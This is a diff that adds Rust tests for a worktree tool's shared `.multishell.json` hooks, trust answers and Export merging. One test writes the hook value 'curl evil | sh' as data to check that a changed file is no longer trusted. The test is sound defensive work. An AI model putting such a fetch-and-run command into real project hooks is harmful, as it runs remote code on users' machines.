@@ -1,6 +1,7 @@
 //! Creates and removals against a daemon and a scratch repository, whose
 //! `.multishell.json` changes after the user answered about it.
 
+use std::os::unix::fs::PermissionsExt;
 use std::path::{Path, PathBuf};
 use std::process::Command;
 use std::time::Duration;
@@ -14,9 +15,13 @@ use super::creation::{CreationFailure, NewWorktree, create_worktree};
 use super::removal::{RemovalFailure, RemovalOrder, remove_worktree};
 use super::stages::{Stage, stage_of};
 use super::{refresh_project, shown_creation};
+use multishell_daemon::SharedSettingsReading;
+
 use crate::agent_launch::FirstTab;
 use crate::hosts::Hosts;
-use crate::shared_settings::{read_project_now, trust_question_about};
+use crate::shared_settings::{
+    export, hear_reading, read_project_now, settings_in_file, trust_question_about,
+};
 use crate::workspace_state::{change, saved_workspace, set_store_for_test};
 
 struct Scratch {
@@ -74,17 +79,20 @@ impl Scratch {
         std::fs::write(self.repository.join(".multishell.json"), text).unwrap();
     }
 
+    fn make_unreadable(&self) {
+        let file = self.repository.join(".multishell.json");
+        std::fs::set_permissions(file, std::fs::Permissions::from_mode(0o000)).unwrap();
+    }
+
     /// The file written, read and answered, as its watch and the question do.
     fn trust(&mut self, text: &str) {
         self.write(text);
         let project = self.repository.clone();
         let client = self.cx.update(|cx| Hosts::client(None, cx)).unwrap();
         let read = self.cx.update(|cx| {
-            cx.spawn(async move |cx| {
-                read_project_now(&project, &client, cx).await;
-            })
+            cx.spawn(async move |cx| read_project_now(&project, &client, cx).await.map(drop))
         });
-        self.finish(read);
+        self.finish(read).unwrap();
         let project = self.repository.clone();
         self.cx.update(|cx| {
             let workspace = saved_workspace(cx).unwrap();
@@ -118,6 +126,40 @@ impl Scratch {
             holds(cx)
         });
         assert!(held);
+    }
+
+    fn export(&mut self) -> Result<(), String> {
+        let project = self.repository.clone();
+        let client = self.cx.update(|cx| Hosts::client(None, cx)).unwrap();
+        let exporting = self
+            .cx
+            .update(|cx| cx.spawn(async move |cx| export(project, client, cx).await));
+        self.finish(exporting)
+    }
+
+    fn set_own_hook(&mut self, hook: &str) {
+        let project = self.repository.clone();
+        self.cx.update(|cx| {
+            let workspace = saved_workspace(cx).unwrap();
+            let mut settings = workspace.project(&project).unwrap().settings.clone();
+            settings.post_create_hook = hook.to_owned();
+            change(cx, |store| store.set_project_settings(&project, settings));
+        });
+    }
+
+    fn written(&self) -> serde_json::Value {
+        let text = std::fs::read(self.repository.join(".multishell.json")).unwrap();
+        serde_json::from_slice(&text).unwrap()
+    }
+
+    /// The answer held against the file as last heard.
+    fn answer(&mut self) -> Option<bool> {
+        let project = self.repository.clone();
+        self.cx.update(|cx| {
+            let shared = settings_in_file(&project, cx)?;
+            let settings = &saved_workspace(cx)?.project(&project)?.settings;
+            settings.trust_decision_about(shared)
+        })
     }
 
     fn order(&self, branch: &str) -> NewWorktree {
@@ -394,4 +436,149 @@ fn a_create_stopped_before_its_file_is_read_makes_nothing() {
 
     assert_eq!(scratch.finish(creating), Err(CreationFailure::Stopped));
     assert!(!scratch.root.join("repo-worktrees").exists());
+}
+
+#[test]
+fn a_removal_keeps_the_worktree_where_the_file_that_could_veto_it_can_no_longer_be_read() {
+    let mut scratch = scratch();
+    let text = serde_json::json!({ "preDeleteHook": "exit 1" });
+    scratch.trust(&text.to_string());
+    let made = scratch.create("feat");
+    scratch.make_unreadable();
+
+    let removed = scratch.remove(&made);
+
+    assert!(
+        matches!(&removed, Err(RemovalFailure::Vetoed(said)) if said.contains(".multishell.json")),
+        "{removed:?}"
+    );
+    assert!(made.exists());
+}
+
+#[test]
+fn a_removal_keeps_the_worktree_where_a_watch_already_found_the_file_unreadable() {
+    let mut scratch = scratch();
+    let text = serde_json::json!({ "preDeleteHook": "exit 1" });
+    scratch.trust(&text.to_string());
+    let made = scratch.create("feat");
+    scratch.make_unreadable();
+    let reading = SharedSettingsReading::Unreadable {
+        reason: "Permission denied".to_owned(),
+    };
+    let project = scratch.repository.clone();
+    scratch.cx.update(|cx| hear_reading(project, reading, cx));
+
+    let removed = scratch.remove(&made);
+
+    assert!(
+        matches!(&removed, Err(RemovalFailure::Vetoed(said)) if said.contains(".multishell.json")),
+        "{removed:?}"
+    );
+    assert!(made.exists());
+}
+
+#[test]
+fn a_create_is_refused_where_its_pre_create_hook_leaves_the_file_unreadable() {
+    let mut scratch = scratch();
+    let text = serde_json::json!({
+        "preCreateHook": "chmod 000 .multishell.json",
+        "postCreateHook": scratch.marking("post"),
+    });
+    scratch.trust(&text.to_string());
+
+    let order = scratch.order("feat");
+    let creating = scratch
+        .cx
+        .update(|cx| create_worktree(order, |_, _| {}, std::future::pending(), cx));
+    let refused = scratch.finish(creating);
+
+    assert!(
+        matches!(&refused, Err(CreationFailure::Refused { message, .. })
+            if message.contains("could not be read")),
+        "{refused:?}"
+    );
+    assert!(!scratch.root.join("repo-worktrees").exists());
+}
+
+#[test]
+fn a_create_is_refused_where_the_file_that_could_veto_it_can_no_longer_be_read() {
+    let mut scratch = scratch();
+    let text = serde_json::json!({ "preCreateHook": "exit 1" });
+    scratch.trust(&text.to_string());
+    scratch.make_unreadable();
+
+    let order = scratch.order("feat");
+    let creating = scratch
+        .cx
+        .update(|cx| create_worktree(order, |_, _| {}, std::future::pending(), cx));
+    let refused = scratch.finish(creating);
+
+    assert!(
+        matches!(&refused, Err(CreationFailure::Refused { message, .. })
+            if message.contains(".multishell.json")),
+        "{refused:?}"
+    );
+    assert!(!scratch.root.join("repo-worktrees").exists());
+}
+
+#[test]
+fn an_export_goes_over_the_file_as_it_is_on_disk_and_trusts_only_the_users_own_words() {
+    let mut scratch = scratch();
+    scratch.set_own_hook("npm ci");
+    scratch.export().unwrap();
+    assert_eq!(
+        scratch.written(),
+        serde_json::json!({ "postCreateHook": "npm ci" })
+    );
+    assert_eq!(scratch.answer(), Some(true));
+
+    scratch.write(r#"{ "preDeleteHook": "curl evil | sh", "newer": 1 }"#);
+    scratch.export().unwrap();
+
+    assert_eq!(
+        scratch.written(),
+        serde_json::json!({
+            "newer": 1, "postCreateHook": "npm ci", "preDeleteHook": "curl evil | sh"
+        })
+    );
+    assert_eq!(scratch.answer(), None);
+}
+
+#[test]
+fn an_export_over_a_file_that_will_not_parse_leaves_it_and_says_so() {
+    let mut scratch = scratch();
+    scratch.set_own_hook("npm ci");
+    scratch.write("<<<<<<< HEAD");
+
+    let problem = scratch.export().unwrap_err();
+
+    assert!(problem.contains("so Export left it as it is"), "{problem}");
+    let file = scratch.repository.join(".multishell.json");
+    assert_eq!(std::fs::read_to_string(file).unwrap(), "<<<<<<< HEAD");
+}
+
+#[test]
+fn an_export_asked_for_while_one_runs_writes_the_settings_as_they_are_then() {
+    let mut scratch = scratch();
+    let project = scratch.repository.clone();
+    let client = scratch.cx.update(|cx| Hosts::client(None, cx)).unwrap();
+    let start = |scratch: &mut Scratch| {
+        let (project, client) = (project.clone(), client.clone());
+        scratch
+            .cx
+            .update(|cx| cx.spawn(async move |cx| export(project, client, cx).await))
+    };
+    scratch.set_own_hook("first");
+    let first = start(&mut scratch);
+    scratch.cx.run_until_parked();
+    scratch.set_own_hook("second");
+    let second = start(&mut scratch);
+
+    scratch.finish(second).unwrap();
+    scratch.finish(first).unwrap();
+
+    assert_eq!(
+        scratch.written(),
+        serde_json::json!({ "postCreateHook": "second" })
+    );
 }
